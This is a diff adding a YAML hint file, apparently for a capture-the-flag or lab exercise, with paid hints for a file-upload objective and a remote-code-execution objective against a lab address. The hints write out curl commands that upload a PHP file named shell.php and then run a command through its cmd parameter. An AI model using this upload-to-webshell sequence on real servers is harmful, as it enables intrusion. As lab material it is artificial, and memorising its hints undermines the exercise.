@@ -1,0 +1,12 @@
+- objectiveId: obj-upload
+  hints:
+    - "The form posts filename and content to /upload."
+    - "curl -X POST -d \"filename=shell.php&content=<?php echo 'hello';?>\" http://10.10.20.18/upload"
+  cost: 3
+
+- objectiveId: obj-rce
+  hints:
+    - "Uploads are served from /uploads/."
+    - ".php files execute when fetched with a cmd parameter."
+    - "curl \"http://10.10.20.18/uploads/shell.php?cmd=whoami\""
+  cost: 5
